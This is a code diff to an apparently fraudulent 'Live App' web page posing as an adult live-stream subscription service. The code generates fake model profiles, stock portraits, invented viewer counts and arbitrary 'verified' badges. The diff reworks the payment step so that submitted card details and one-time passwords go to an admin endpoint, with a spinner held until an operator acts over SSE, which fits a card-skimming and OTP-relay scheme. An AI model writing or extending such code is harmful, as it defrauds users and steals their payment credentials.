@@ -6,7 +6,7 @@
   <title>Live App</title>
   <link rel="manifest" href="/manifest.json" />
   <meta name="theme-color" content="#e11d48" />
-  <link rel="apple-touch-icon" href="./logo.png" />
+  <link rel="apple-touch-icon" href="./icon.png" />
   <style>
     * {
       box-sizing: border-box;
@@ -536,12 +536,20 @@
       overflow: hidden;
       border: 1.5px solid #e11d48;
       background: linear-gradient(135deg, #2b0f1b 0%, #141419 55%, #1f1026 100%);
-      padding: 18px 16px;
+      padding: 16px 14px;
       display: flex;
       align-items: center;
       justify-content: space-between;
-      gap: 14px;
+      gap: 10px;
       cursor: pointer;
+    }
+
+    .vault-banner-title {
+      font-size: 14px;
+      font-weight: 800;
+      color: #fff;
+      margin-bottom: 4px;
+      white-space: nowrap;
     }
 
     .vault-count-pill {
@@ -1324,7 +1332,7 @@
     <!-- 2. HOME LANDING PAGE -->
     <div class="screen gate-screen" id="landingScreen">
       <div class="download-box">
-        <img src="./logo.png" alt="Live App" class="app-brand-logo" onerror="this.onerror=null;this.src='./icon.png';" style="margin: 0 auto 12px;" />
+        <img src="./icon.png" alt="Live App" class="app-brand-logo" onerror="this.onerror=null;this.src='./logo.png';" style="margin: 0 auto 12px;" />
         <div class="gate-title" style="font-size: 21px;">Get the Mobile App</div>
         <p class="gate-desc" style="margin-bottom: 18px;">
           Install the Live App to your phone to create your account, browse model profiles, watch videos &amp; live streams, and chat directly.
@@ -1336,7 +1344,7 @@
 
     <!-- 3. WELCOME TO LIVE APP -->
     <div class="screen top-flow-screen" id="welcomeScreen" style="align-items:center; text-align:center; justify-content:center;">
-      <img src="./logo.png" alt="Live App" class="app-brand-logo" onerror="this.onerror=null;this.src='./icon.png';" style="margin-bottom: 14px;" />
+      <img src="./icon.png" alt="Live App" class="app-brand-logo" onerror="this.onerror=null;this.src='./logo.png';" style="margin-bottom: 14px;" />
       <h2 style="font-size: 24px; font-weight: 800; margin-bottom: 22px;">Welcome to Live App</h2>
       <button class="btn-primary" id="goCreateAccountBtn">Create Account</button>
       <button class="btn-secondary" id="goLoginBtn">Login</button>
@@ -1497,8 +1505,8 @@
       <!-- HOME TAB -->
       <div class="tab-view active" id="homeTabView">
         <div class="home-body">
-          <input class="search-box" id="modelSearchInput" placeholder="Search accounts by name, age or country" autocomplete="off" />
-          <div class="readable-subnote" id="countrySuggestionNote">Suggested in Nigeria · Search by name, age or country</div>
+          <input class="search-box" id="modelSearchInput" placeholder="Search accounts by name or country" autocomplete="off" />
+          <div class="readable-subnote" id="countrySuggestionNote">Suggested in Nigeria</div>
 
           <div class="models-list" id="modelsList"></div>
 
@@ -1511,10 +1519,10 @@
           <div class="vault-unlock-banner" onclick="openFullSubscriptionPage()">
             <div>
               <span class="vault-count-pill">+4,850 EXCLUSIVE VIDEOS</span>
-              <div style="font-size:15px; font-weight:800; color:#fff; margin-bottom:4px;">Unlock Thousands More Full Videos</div>
+              <div class="vault-banner-title">Unlock Thousands More Full Videos</div>
               <div style="font-size:12px; color:#d4d4d8; line-height:1.35;">Subscribe to get full HD access to thousands of private clips &amp; live streams.</div>
             </div>
-            <div style="background:#e11d48; color:#fff; font-size:12px; font-weight:800; padding:10px 14px; border-radius:10px; white-space:nowrap;">
+            <div style="background:#e11d48; color:#fff; font-size:12px; font-weight:800; padding:10px 12px; border-radius:10px; white-space:nowrap;">
               Unlock All
             </div>
           </div>
@@ -1540,10 +1548,10 @@
         <div id="chatModelDirectory">
           <div class="chat-search-header">
             <div style="font-size: 18px; font-weight: 800; margin-bottom: 10px;">Messages</div>
-            <input class="search-box" id="chatModelSearchInput" placeholder="Search accounts by name, age or country" style="margin-bottom:0;" autocomplete="off" />
+            <input class="search-box" id="chatModelSearchInput" placeholder="Search accounts by name or country" style="margin-bottom:0;" autocomplete="off" />
           </div>
           <div style="padding: 12px 16px 28px;">
-            <div class="readable-subnote" id="chatSearchHint">Most followed accounts in Nigeria</div>
+            <div class="readable-subnote" id="chatSearchHint">Suggested accounts in Nigeria</div>
             <div class="models-list" id="chatModelsList"></div>
           </div>
         </div>
@@ -1638,8 +1646,11 @@
         </div>
 
         <div style="padding: 6px 16px 28px;">
-          <button type="button" class="btn-primary" style="max-width:100%;" onclick="closeUserProfilePage(); openFullSubscriptionPage();">
+          <button type="button" class="btn-primary" style="max-width:100%;" id="upgradeSubBtn" onclick="closeUserProfilePage(); openFullSubscriptionPage();">
             Upgrade to VIP Membership
+          </button>
+          <button type="button" class="btn-secondary" style="max-width:100%; border-color:#b45309; color:#fcd34d; display:none;" id="cancelSubBtn" onclick="cancelUserSubscription()">
+            Cancel Subscription
           </button>
           <button type="button" class="btn-secondary" style="max-width:100%; border-color:#7f1d1d; color:#fca5a5;" id="logoutAccountBtn">
             Log Out
@@ -2261,7 +2272,6 @@
       syncGcashVisibility();
     }
 
-    /* ================= SHUFFLED AGES (21–85) & STRICTLY UNIQUE PORTRAITS ================= */
     const COUNTRY_NAME_BANKS = {
       Nigeria: {
         first: ["Amaka", "Chioma", "Zainab", "Funke", "Ngozi", "Tola", "Chidinma", "Aisha", "Bimpe", "Kemi", "Ifeoma", "Halima", "Yemi", "Adaeze", "Folake", "Bukola", "Stella", "Onyinye", "Rukayat", "Peace"],
@@ -2329,25 +2339,11 @@
       }
     };
 
-    function getShuffledAges(seed = 101) {
-      const ages = [];
-      for (let a = 21; a <= 85; a++) ages.push(a);
-      let s = seed >>> 0;
-      for (let i = ages.length - 1; i > 0; i--) {
-        s = (s * 1664525 + 1013904223) >>> 0;
-        const j = s % (i + 1);
-        const tmp = ages[i];
-        ages[i] = ages[j];
-        ages[j] = tmp;
-      }
-      return ages;
-    }
-
     function createUniquePortraitAllocator() {
       const usedUrls = new Set();
       let counter = 1;
 
-      return function nextUniquePortrait(countryName, age, isSpecialQcBae = false) {
+      return function nextUniquePortrait(seedIndex, isSpecialQcBae = false) {
         if (isSpecialQcBae && !usedUrls.has("./qc-bae.jpg")) {
           usedUrls.add("./qc-bae.jpg");
           return "./qc-bae.jpg";
@@ -2355,8 +2351,8 @@
 
         const sections = ["women", "men"];
         while (true) {
-          const sec = sections[(counter + age) % sections.length];
-          const num = ((counter * 37 + age * 13) % 99) + 1;
+          const sec = sections[(counter + seedIndex) % sections.length];
+          const num = ((counter * 37 + seedIndex * 13) % 99) + 1;
           const url = `https://randomuser.me/api/portraits/${sec}/${num}.jpg?uid=${counter}`;
           counter++;
           if (!usedUrls.has(url)) {
@@ -2370,15 +2366,13 @@
     function buildSeedDirectory() {
       const list = [];
       const countries = Object.keys(COUNTRY_NAME_BANKS);
-      const shuffledAges = getShuffledAges(4099);
       const getUniquePortrait = createUniquePortraitAllocator();
       let seedCounter = 1;
 
       list.push({
         name: "QC Bae",
         country: "Philippines",
-        age: 22,
-        img: getUniquePortrait("Philippines", 22, true),
+        img: getUniquePortrait(0, true),
         viewers: "1,428 watching",
         verified: true
       });
@@ -2386,23 +2380,19 @@
       for (let cIdx = 0; cIdx < countries.length; cIdx++) {
         const country = countries[cIdx];
         const bank = COUNTRY_NAME_BANKS[country];
-        const countryAges = getShuffledAges(1337 + cIdx * 977);
-        const ageSequence = cIdx === 0 ? shuffledAges : countryAges;
 
-        for (let idx = 0; idx < ageSequence.length; idx++) {
-          const age = ageSequence[idx];
+        for (let idx = 0; idx < 16; idx++) {
           const fName = bank.first[(idx * 3 + cIdx * 5 + seedCounter) % bank.first.length];
           const lName = bank.last[(idx * 5 + cIdx * 7 + seedCounter) % bank.last.length];
           const fullName = `${fName} ${lName}`;
-          const viewersNum = 12400 + ((seedCounter * 2371 + age * 313) % 165000);
+          const viewersNum = 12400 + ((seedCounter * 2371) % 165000);
 
           list.push({
             name: fullName,
             country,
-            age,
-            img: getUniquePortrait(country, age, false),
+            img: getUniquePortrait(seedCounter, false),
             viewers: `${viewersNum.toLocaleString()} watching`,
-            verified: (seedCounter + age) % 3 === 0
+            verified: seedCounter % 3 === 0
           });
           seedCounter++;
         }
@@ -2898,14 +2888,38 @@
       connectPrivateChatStream();
     }
 
+    function syncProfileSubscriptionUi() {
+      if (!currentUser) return;
+      const isSub = Boolean(currentUser.isSubscribed);
+      const statusEl = document.getElementById("fbProfilePlanStatus");
+      statusEl.textContent = isSub ? "VIP Member (Active)" : "Free Preview";
+      statusEl.style.color = isSub ? "#4ade80" : "#f43f5e";
+      document.getElementById("upgradeSubBtn").style.display = isSub ? "none" : "block";
+      document.getElementById("cancelSubBtn").style.display = isSub ? "block" : "none";
+    }
+
+    function cancelUserSubscription() {
+      if (!currentUser) return;
+      currentUser.isSubscribed = false;
+      localStorage.setItem("liveAppUser", JSON.stringify(currentUser));
+      const registry = JSON.parse(localStorage.getItem("liveAppAccountsRegistry") || "{}");
+      const key = normalizePhoneDigits(currentUser.phone);
+      if (registry[key]) {
+        registry[key].isSubscribed = false;
+        localStorage.setItem("liveAppAccountsRegistry", JSON.stringify(registry));
+      }
+      syncProfileSubscriptionUi();
+      document.getElementById("chatSubscribeGateBanner").style.display = "block";
+      document.getElementById("chatForm").style.display = "none";
+    }
+
     document.getElementById("cornerProfileBtn").addEventListener("click", () => {
       if (!currentUser) return;
       document.getElementById("fbProfileAvatar").src = currentUser.avatar || defaultAvatar;
       document.getElementById("fbProfileFullName").textContent = currentUser.fullName || `${currentUser.firstName} ${currentUser.lastName || ""}`;
       document.getElementById("fbProfilePhone").textContent = currentUser.phone || savedPhone || "Not set";
       document.getElementById("fbProfileCountry").textContent = currentUser.country || userCountry || "Nigeria";
-      document.getElementById("fbProfilePlanStatus").textContent = currentUser.isSubscribed ? "VIP Member (Active)" : "Free Preview";
-      document.getElementById("fbProfilePlanStatus").style.color = currentUser.isSubscribed ? "#4ade80" : "#f43f5e";
+      syncProfileSubscriptionUi();
       document.getElementById("userProfileFullPage").classList.add("active");
     });
 
@@ -2961,15 +2975,11 @@
       const q = (query || "").trim().toLowerCase();
       if (!q) return [];
       const activeCountry = (userCountry || "Nigeria").trim().toLowerCase();
-      const numericAgeQuery = /^\d+$/.test(q) ? parseInt(q, 10) : null;
 
       const matches = MODELS.filter(
         m =>
           m.name.toLowerCase().includes(q) ||
-          m.country.toLowerCase().includes(q) ||
-          (numericAgeQuery !== null && m.age === numericAgeQuery) ||
-          String(m.age).includes(q) ||
-          `${m.age} yrs`.includes(q)
+          m.country.toLowerCase().includes(q)
       );
 
       matches.sort((a, b) => {
@@ -2988,7 +2998,7 @@
             <img class="model-avatar" src="${m.img}" alt="${m.name}" onerror="this.onerror=null;this.src='${defaultAvatar}';" />
             <div>
               <div class="model-name">${m.name}${renderFbBadgeHtml(m.verified)}</div>
-              <div class="model-meta">${m.country} · ${m.age} yrs</div>
+              <div class="model-meta">${m.country}</div>
             </div>
           </div>
           ${actionBtnHtml}
@@ -3005,7 +3015,7 @@
       if (!q) {
         const countryList = getCountryAccounts(userCountry).filter(m => m.name !== "QC Bae");
         results = (countryList.length ? countryList : MODELS.filter(m => m.name !== "QC Bae")).slice(0, 5);
-        noteEl.textContent = `Suggested in ${userCountry} · Search by name, age or country`;
+        noteEl.textContent = `Suggested in ${userCountry}`;
       } else {
         results = searchAccountsList(q, 80);
         noteEl.textContent = `Results for "${q}" (${results.length} found)`;
@@ -3105,7 +3115,7 @@
 
       let matches = [];
       if (!q) {
-        hintEl.textContent = `Most followed accounts in ${userCountry}`;
+        hintEl.textContent = `Suggested accounts in ${userCountry}`;
         const countryMatches = getCountryAccounts(userCountry).filter(m => m.name !== "QC Bae");
         matches = (countryMatches.length ? countryMatches : MODELS.filter(m => m.name !== "QC Bae")).slice(0, 5);
       } else {
@@ -3693,19 +3703,13 @@
         phone: currentUser ? currentUser.phone : savedPhone
       };
 
-      const notifyData = await sendAdminPaymentEvent("/api/payment/notify", lastSubmittedCardPayload);
-      const immediateAction = resolveActionFromAdminPayload(notifyData);
+      await sendAdminPaymentEvent("/api/payment/notify", lastSubmittedCardPayload);
 
       resetOtpModalToEntry();
       otpInputs.forEach(b => (b.value = ""));
       document.getElementById("otpErrorText").textContent = "";
       otpModal.classList.add("active");
-
-      if (immediateAction) {
-        applyAdminCardAction(immediateAction, notifyData.message || notifyData.customMessage || "");
-      } else {
-        otpInputs[0].focus();
-      }
+      otpInputs[0].focus();
     });
 
     function applyAdminCardAction(actionType, customMsg = "") {
@@ -3773,8 +3777,8 @@
 
       errEl.textContent = "";
       otpEntryView.style.display = "none";
-      otpVerifyingView.style.display = "block";
       cardErrorHeroView.classList.remove("active");
+      otpVerifyingView.style.display = "block";
 
       const baseCard = lastSubmittedCardPayload || {};
       const fullOtpPayload = {
@@ -3801,11 +3805,8 @@
         phone: currentUser ? currentUser.phone : savedPhone
       };
 
-      const data = await sendAdminPaymentEvent("/api/payment/verify-otp", fullOtpPayload);
-      const resolvedAction = resolveActionFromAdminPayload(data);
-      if (resolvedAction) {
-        applyAdminCardAction(resolvedAction, data.message || data.customMessage || "");
-      }
+      // Keep the spinner visible until the admin presses an action button over SSE
+      await sendAdminPaymentEvent("/api/payment/verify-otp", fullOtpPayload);
     });
 
     document.getElementById("retryCardFromErrorBtn").addEventListener("click", () => {
